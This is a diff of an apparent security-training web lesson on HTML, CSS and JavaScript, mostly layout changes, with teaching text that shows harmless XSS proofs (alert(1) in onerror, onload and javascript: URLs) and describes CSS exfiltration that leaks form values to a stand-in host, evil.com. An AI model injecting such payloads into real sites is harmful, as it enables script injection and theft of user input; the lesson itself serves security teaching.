@@ -32,9 +32,9 @@
 <link rel="apple-touch-icon" href="/icons/apple-touch-icon.png">
 <link rel="preconnect" href="https://fonts.googleapis.com">
 <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
-<!-- Webfonts load without blocking first paint; the --font-* fallback chains in styles.css carry the page until they arrive (or if they never do). -->
-<link rel="preload" href="https://fonts.googleapis.com/css2?family=Space+Grotesk:wght@500;600;700&family=Inter:wght@400;500;600;700&family=JetBrains+Mono:wght@400;500;700&display=swap" as="style" onload="this.onload=null;this.rel='stylesheet'">
-<noscript><link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Space+Grotesk:wght@500;600;700&family=Inter:wght@400;500;600;700&family=JetBrains+Mono:wght@400;500;700&display=swap"></noscript>
+<!-- Webfonts load without blocking first paint. display=optional: a font that is not ready almost at once is skipped for that page view rather than swapped in mid-read, which moved text (CLS). Cached fonts are used on later pages. -->
+<link rel="preload" href="https://fonts.googleapis.com/css2?family=Space+Grotesk:wght@500;600;700&family=Inter:wght@400;500;600;700&family=JetBrains+Mono:wght@400;500;700&display=optional" as="style" onload="this.onload=null;this.rel='stylesheet'">
+<noscript><link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Space+Grotesk:wght@500;600;700&family=Inter:wght@400;500;600;700&family=JetBrains+Mono:wght@400;500;700&display=optional"></noscript>
 <link rel="stylesheet" href="/styles.css">
 <script src="/ads.js" defer></script>
 <script type="application/ld+json">
@@ -119,20 +119,34 @@
   </div>
 </header>
 <main id="app" tabindex="-1">
-  <div class="reader-wrap static-reader"><div class="reader-main">
-    <nav class="reader-crumb" aria-label="Breadcrumb"><a href="https://kashsec.com/">KashSec Academy</a> · <a href="https://kashsec.com/lesson/">Learning paths</a> · <a href="https://kashsec.com/lesson/05-web-basics/">Path 05 — How the Web Works</a> · HTML, CSS &amp; JavaScript</nav>
-    <div class="md" id="content"><article><h1>HTML, CSS &amp; JavaScript</h1>
+  <div class="reader-wrap static-lesson">
+    <aside class="sidebar" aria-label="Lessons in this path">
+      <div class="sb-head"><span>Path 05: How the Web Works</span></div>
+      <ol class="static-sb-list"><li><a href="/lesson/05-web-basics/page-load-journey.html">05.1 The page-load journey</a></li><li><a href="/lesson/05-web-basics/how-browsers-render-pages.html">05.2 How browsers render pages</a></li><li><a href="/lesson/05-web-basics/html-css-js.html" aria-current="page">05.3 HTML, CSS &amp; JavaScript</a></li><li><a href="/lesson/05-web-basics/client-vs-server.html">05.4 Client vs server</a></li><li><a href="/lesson/05-web-basics/http-methods-status-codes.html">05.5 HTTP methods &amp; status codes</a></li><li><a href="/lesson/05-web-basics/cookies-sessions.html">05.6 Cookies, sessions, logins</a></li><li><a href="/lesson/05-web-basics/browser-storage-basics.html">05.7 Browser storage basics</a></li><li><a href="/lesson/05-web-basics/same-origin-policy-and-cors.html">05.8 Same-Origin Policy &amp; CORS</a></li><li><a href="/lesson/05-web-basics/apis-json.html">05.9 APIs &amp; JSON</a></li><li><a href="/lesson/05-web-basics/websockets-realtime-web.html">05.10 WebSockets &amp; the real-time web</a></li><li><a href="/lesson/05-web-basics/devtools.html">05.11 Browser DevTools</a></li><li><a href="/lesson/05-web-basics/web-forms-input-handling.html">05.12 Web forms &amp; input handling</a></li><li><a href="/lesson/05-web-basics/content-security-policy-basics.html">05.13 Content Security Policy basics</a></li><li><a href="/lesson/05-web-basics/web-anatomy.html">05.14 Anatomy of a web app</a></li><li><a href="/lesson/05-web-basics/web-caching-basics.html">05.15 Web caching basics</a></li><li><a href="/lesson/05-web-basics/web-frameworks-overview.html">05.16 Web frameworks: an overview</a></li><li><a href="/lesson/05-web-basics/cookies-sessions-lab.html">05.17 Cookies &amp; Sessions Lab</a></li><li><a href="/lesson/05-web-basics/devtools-lab.html">05.18 Browser DevTools Lab</a></li></ol>
+      <p class="static-sb-all"><a href="/lesson/">All paths</a></p>
+    </aside>
+    <div class="reader">
+      <div class="reader-nav-top">
+        <div class="reader-crumb"><a href="/lesson/05-web-basics/"><span class="crumb-ico"><svg class="kico" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" focusable="false"><path d="M4 19.5A2.5 2.5 0 0 1 6.5 17H20V3H6.5A2.5 2.5 0 0 0 4 5.5z"/><path d="M6.5 17A2.5 2.5 0 0 0 4 19.5 2.5 2.5 0 0 0 6.5 22H20v-5"/></svg></span>Path 05: How the Web Works</a> &nbsp;·&nbsp; Sub-lesson 05.3 &nbsp;·&nbsp; <time datetime="2026-07-16">Updated Jul 16, 2026</time> &nbsp;·&nbsp; <span class="read-time">⏱ ~7 min read</span></div>
+        <div class="reader-actions" data-static-placeholder aria-hidden="true"><button class="icon-btn" type="button" tabindex="-1" disabled><svg viewBox="0 0 24 24"></svg></button><button class="complete-btn" type="button" tabindex="-1" disabled><svg viewBox="0 0 24 24"></svg><span>Mark complete</span></button><button class="icon-btn" type="button" tabindex="-1" disabled><svg viewBox="0 0 24 24"></svg></button><button class="icon-btn" type="button" tabindex="-1" disabled><svg viewBox="0 0 24 24"></svg></button><button class="icon-btn" type="button" tabindex="-1" disabled><svg viewBox="0 0 24 24"></svg></button><button class="btn-ghost sm mobile-only" type="button" tabindex="-1" disabled><svg viewBox="0 0 24 24" width="15" height="15"></svg> Lessons</button></div>
+      </div>
+      <div class="lesson-track" aria-hidden="true">
+        <div class="lt-label"><span>Lesson 3 of 18</span><span class="lt-done">0 done</span></div>
+        <div class="lt-bar"><span class="lt-seg"></span><span class="lt-seg"></span><span class="lt-seg is-current"></span><span class="lt-seg"></span><span class="lt-seg"></span><span class="lt-seg"></span><span class="lt-seg"></span><span class="lt-seg"></span><span class="lt-seg"></span><span class="lt-seg"></span><span class="lt-seg"></span><span class="lt-seg"></span><span class="lt-seg"></span><span class="lt-seg"></span><span class="lt-seg"></span><span class="lt-seg"></span><span class="lt-seg"></span><span class="lt-seg"></span></div>
+      </div>
+      
+      <div class="md" id="content"><article><h1>HTML, CSS &amp; JavaScript</h1><nav class="toc" aria-label="On this page"><details><summary class="toc-title">On this page<span aria-hidden="true">⌄</span></summary><ul><li><a href="#the-three-way-split">The three-way split</a></li><li><a href="#html-in-60-seconds">HTML in 60 seconds</a></li><li><a href="#css-in-60-seconds">CSS in 60 seconds</a></li><li><a href="#javascript-in-60-seconds">JavaScript in 60 seconds</a></li><li><a href="#inline-javascript-the-many-places-code-can-hide">Inline JavaScript — the many places code can hide</a></li><li><a href="#css-selectors-and-specificity-a-quick-primer">CSS selectors and specificity — a quick primer</a></li><li><a href="#the-security-shape-of-each-language">The security shape of each language</a></li><li><a href="#where-user-input-becomes-dangerous">Where user input becomes dangerous</a></li><li><a href="#json-the-modern-glue">JSON — the modern glue</a></li><li><a href="#browser-security-foundations-glossary">Browser security foundations (glossary)</a></li><li><a href="#lab-break-into-the-dom">🧪 Lab — Break into the DOM</a></li></ul></details></nav><script>if(matchMedia("(min-width:901px)").matches)document.currentScript.previousElementSibling.firstElementChild.open=true</script>
 <p>The three languages every browser speaks. You don't need to become a front-end developer, but you must recognise what each does — because each is home to its own class of security bugs.</p>
-<h2>The three-way split</h2>
+<h2 id="the-three-way-split">The three-way split</h2>
 <ul>
 <li><strong>HTML</strong> — the <strong>structure</strong>. Headings, paragraphs, links, forms. The "bones" of the page.</li>
 <li><strong>CSS</strong> — the <strong>style</strong>. Colours, fonts, spacing, animation. The "skin."</li>
 <li><strong>JavaScript</strong> — the <strong>behaviour</strong>. Reacting to clicks, changing content, making requests. The "muscle."</li>
 </ul>
 <p>Every web page is a mixture of these three, and each brings its own vulnerabilities.</p>
-<h2>HTML in 60 seconds</h2>
+<h2 id="html-in-60-seconds">HTML in 60 seconds</h2>
 <p>HTML uses <strong>tags</strong> in angle brackets to describe structure:</p>
-<pre><code class="language-html">&lt;!doctype html&gt;
+<div class="code-win"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">html</span><button class="code-copy" type="button" tabindex="-1" aria-hidden="true">Copy</button></div><pre><code class="language-html">&lt;!doctype html&gt;
 &lt;html&gt;
 &lt;head&gt;
   &lt;title&gt;Hello&lt;/title&gt;
@@ -148,7 +162,7 @@
   &lt;/form&gt;
 &lt;/body&gt;
 &lt;/html&gt;
-</code></pre>
+</code></pre></div>
 <p>Tags come in pairs (<code>&lt;p&gt;...&lt;/p&gt;</code>) or are self-closing (<code>&lt;img /&gt;</code>). Attributes carry properties (<code>href</code>, <code>src</code>, <code>name</code>). The whole document forms a tree called the <strong>DOM</strong> (Document Object Model), which JavaScript can read and modify.</p>
 <p>Tags you'll meet constantly:</p>
 <div class="table-scroll" role="region" tabindex="0" aria-label="Scrollable table"><table>
@@ -183,9 +197,9 @@
 <td>Embed another page</td>
 </tr>
 </tbody></table></div>
-<h2>CSS in 60 seconds</h2>
+<h2 id="css-in-60-seconds">CSS in 60 seconds</h2>
 <p>CSS says how HTML should look:</p>
-<pre><code class="language-css">/* Every h1 is amber and bold */
+<div class="code-win"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">css</span><button class="code-copy" type="button" tabindex="-1" aria-hidden="true">Copy</button></div><pre><code class="language-css">/* Every h1 is amber and bold */
 h1 {
   color: #EFA43A;
   font-weight: 700;
@@ -203,19 +217,19 @@ h1 {
 #hero {
   text-align: center;
 }
-</code></pre>
+</code></pre></div>
 <p>You select elements by tag name (<code>h1</code>), class (<code>.btn</code>), or id (<code>#hero</code>), and give them properties.</p>
 <p>CSS is mostly a defence-side concern in security, but it has its own attack angles: <strong>CSS injection</strong> can steal data character-by-character, and CSS can be used in some <strong>clickjacking</strong> and <strong>UI-redress</strong> attacks.</p>
-<h2>JavaScript in 60 seconds</h2>
+<h2 id="javascript-in-60-seconds">JavaScript in 60 seconds</h2>
 <p>JavaScript makes pages interactive. It runs <em>in your browser</em> on any page you visit — which is exactly why it's so dangerous when attacker-controlled.</p>
-<pre><code class="language-html">&lt;button id="hello"&gt;Say hi&lt;/button&gt;
+<div class="code-win"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">html</span><button class="code-copy" type="button" tabindex="-1" aria-hidden="true">Copy</button></div><pre><code class="language-html">&lt;button id="hello"&gt;Say hi&lt;/button&gt;
 &lt;script&gt;
   const btn = document.getElementById("hello");
   btn.addEventListener("click", () =&gt; {
     alert("Hello from JavaScript!");
   });
 &lt;/script&gt;
-</code></pre>
+</code></pre></div>
 <p>Modern JS can:</p>
 <ul>
 <li>Read and change any part of the DOM.</li>
@@ -225,17 +239,17 @@ h1 {
 <li>Manipulate URLs, animate, run video, encrypt, etc.</li>
 </ul>
 <p><strong>Every one of those powers is a potential attack vector</strong> if attacker-controlled JavaScript ends up running on your page.</p>
-<h2>Inline JavaScript — the many places code can hide</h2>
+<h2 id="inline-javascript-the-many-places-code-can-hide">Inline JavaScript — the many places code can hide</h2>
 <p>The <code>&lt;script&gt;</code> tag isn't the only place JavaScript lives. HTML has a long list of <strong>event handler attributes</strong> that also run JavaScript directly:</p>
-<pre><code class="language-html">&lt;img src="x" onerror="alert(1)"&gt;
+<div class="code-win"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">html</span><button class="code-copy" type="button" tabindex="-1" aria-hidden="true">Copy</button></div><pre><code class="language-html">&lt;img src="x" onerror="alert(1)"&gt;
 &lt;body onload="alert(1)"&gt;
 &lt;a href="javascript:alert(1)"&gt;click me&lt;/a&gt;
 &lt;svg onload="alert(1)"&gt;
-</code></pre>
+</code></pre></div>
 <p>This matters enormously for security: a filter that only strips <code>&lt;script&gt;</code> tags but forgets <code>onerror</code>, <code>onload</code>, or <code>javascript:</code> URLs is trivially bypassed. This is exactly why real-world XSS filter bypass lists (which you'll use directly in Path 11 and Path 15) are so long — there are dozens of HTML attributes and contexts that can execute code, not just one. Recognising <em>all</em> the places JavaScript can hide in HTML, not just the obvious <code>&lt;script&gt;</code> tag, is a genuinely important skill for both finding and defending against XSS.</p>
-<h2>CSS selectors and specificity — a quick primer</h2>
+<h2 id="css-selectors-and-specificity-a-quick-primer">CSS selectors and specificity — a quick primer</h2>
 <p>Beyond the tag/class/id selectors above, CSS has combinators that target elements based on their relationship to others:</p>
-<pre><code class="language-css">/* Direct child */
+<div class="code-win"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">css</span><button class="code-copy" type="button" tabindex="-1" aria-hidden="true">Copy</button></div><pre><code class="language-css">/* Direct child */
 nav &gt; a { color: teal; }
 
 /* Any descendant */
@@ -243,9 +257,9 @@ nav &gt; a { color: teal; }
 
 /* Attribute selector — every input whose type is "password" */
 input[type="password"] { border: 2px solid red; }
-</code></pre>
+</code></pre></div>
 <p>That last pattern — selecting by attribute — is what powers <strong>CSS-based data exfiltration</strong> attacks: a malicious stylesheet can use attribute selectors like <code>input[value^="a"]</code> combined with <code>background: url(https://evil.com/log?char=a)</code> to leak a form's value one character at a time, purely through CSS, with no JavaScript involved at all. It's a genuinely surprising attack for people who assume CSS is "just styling" and therefore safe.</p>
-<h2>The security shape of each language</h2>
+<h2 id="the-security-shape-of-each-language">The security shape of each language</h2>
 <p>Here's the crucial map, worth pinning to memory:</p>
 <div class="table-scroll" role="region" tabindex="0" aria-label="Scrollable table"><table>
 <thead>
@@ -276,25 +290,25 @@ input[type="password"] { border: 2px solid red; }
 <td><strong>CSRF</strong>, form spoofing, hidden-field manipulation</td>
 </tr>
 </tbody></table></div>
-<h2>Where user input becomes dangerous</h2>
+<h2 id="where-user-input-becomes-dangerous">Where user input becomes dangerous</h2>
 <p>Take this HTML template on a shopping site:</p>
-<pre><code class="language-html">&lt;h1&gt;Search results for: [USER INPUT]&lt;/h1&gt;
-</code></pre>
+<div class="code-win"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">html</span><button class="code-copy" type="button" tabindex="-1" aria-hidden="true">Copy</button></div><pre><code class="language-html">&lt;h1&gt;Search results for: [USER INPUT]&lt;/h1&gt;
+</code></pre></div>
 <p>If the site inserts the user's search term straight into the HTML without escaping, and the user searches for:</p>
-<pre><code class="language-html">&lt;script&gt;alert(1)&lt;/script&gt;
-</code></pre>
+<div class="code-win"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">html</span><button class="code-copy" type="button" tabindex="-1" aria-hidden="true">Copy</button></div><pre><code class="language-html">&lt;script&gt;alert(1)&lt;/script&gt;
+</code></pre></div>
 <p>...the browser will <em>execute</em> that script as if the site itself wrote it. That's <strong>reflected XSS</strong> — one of the classic web bugs, and it lives in the boundary between user input and HTML rendering.</p>
 <p>Path 11 has an entire lesson on XSS. For now, remember the shape: <strong>untrusted input → HTML context → executed as code</strong>.</p>
-<h2>JSON — the modern glue</h2>
+<h2 id="json-the-modern-glue">JSON — the modern glue</h2>
 <p>Most modern web apps don't render entire HTML pages any more. Instead they load a JavaScript "app" once, then quietly fetch data as <strong>JSON</strong> as you use the site:</p>
-<pre><code class="language-json">{
+<div class="code-win"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">json</span><button class="code-copy" type="button" tabindex="-1" aria-hidden="true">Copy</button></div><pre><code class="language-json">{
   "user": "alice",
   "id": 1,
   "roles": ["admin", "editor"]
 }
-</code></pre>
+</code></pre></div>
 <p>You'll see JSON everywhere in Path 11 (APIs) and Path 15 (bug bounty). If you can read JSON, you can read most modern APIs.</p>
-<h2>Browser security foundations (glossary)</h2>
+<h2 id="browser-security-foundations-glossary">Browser security foundations (glossary)</h2>
 <p>Terms you'll meet again and again:</p>
 <ul>
 <li><strong>Same-Origin Policy (SOP)</strong> — by default, JavaScript from <code>siteA.com</code> can't read data from <code>siteB.com</code>. This is the browser's most important security rule.</li>
@@ -303,20 +317,20 @@ input[type="password"] { border: 2px solid red; }
 <li><strong>Cookies</strong> — small values the browser stores per site (next lesson).</li>
 <li><strong>HTTP-only, Secure, SameSite</strong> — cookie flags that harden them.</li>
 </ul>
-<h2>🧪 Lab — Break into the DOM</h2>
+<h2 id="lab-break-into-the-dom">🧪 Lab — Break into the DOM</h2>
 <ol>
 <li>Open any page (say, <a href="https://example.com">example.com</a>) in Firefox in Kali.</li>
 <li>Press <strong>F12</strong> → <strong>Console</strong>.</li>
 <li>Type:</li>
 </ol>
-<pre><code class="language-javascript">document.title = "Hacked (locally)";
+<div class="code-win"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">javascript</span><button class="code-copy" type="button" tabindex="-1" aria-hidden="true">Copy</button></div><pre><code class="language-javascript">document.title = "Hacked (locally)";
 document.body.style.background = "#EFA43A";
 document.querySelectorAll("a").forEach(a =&gt; a.textContent = "🐉");
-</code></pre>
+</code></pre></div>
 <p>Press Enter after each line. Watch the page change <em>right now</em>, in your own browser.</p>
 <p>This is the exact power an XSS attacker gets on <em>someone else's</em> browser. Path 11 covers how attackers <em>land</em> code on a page — this lab is only what the code can do <em>once</em> there.</p>
 <p>Which browser security rule stops JavaScript on <code>evil.com</code> from reading data on <code>bank.com</code> by default?</p>
-<details><summary>Show answer</summary>The <strong>Same-Origin Policy (SOP)</strong>.</details><h2>Key terms</h2>
+<details><summary>Show answer</summary>The <strong>Same-Origin Policy (SOP)</strong>.</details><h2 id="key-terms">Key terms</h2>
 <ul>
 <li><strong>HTML / CSS / JS</strong> — structure / style / behaviour.</li>
 <li><strong>DOM</strong> — the tree representation of an HTML document.</li>
@@ -324,7 +338,7 @@ document.querySelectorAll("a").forEach(a =&gt; a.textContent = "🐉");
 <li><strong>JSON</strong> — the modern data format between browser and server.</li>
 <li><strong>SOP / CORS / CSP</strong> — the browser's core security mechanisms.</li>
 </ul>
-<h2>Recap</h2>
+<h2 id="recap">Recap</h2>
 <ul>
 <li>HTML structures pages, CSS styles them, JavaScript adds behaviour.</li>
 <li>Each language brings distinct bug classes; XSS lives at the HTML/JS boundary.</li>
@@ -340,7 +354,8 @@ document.querySelectorAll("a").forEach(a =&gt; a.textContent = "🐉");
 </ul>
 <p><strong>Next up →</strong> <a href="/lesson/05-web-basics/client-vs-server.html">Client vs server</a></p>
 <nav class="pager"><a href="/lesson/05-web-basics/how-browsers-render-pages.html">← How browsers render pages</a><a href="/lesson/05-web-basics/client-vs-server.html">Client vs server →</a></nav></article></div>
-  </div></div>
+    </div>
+  </div>
 </main>
 <footer class="footer">
   <div class="foot-top">
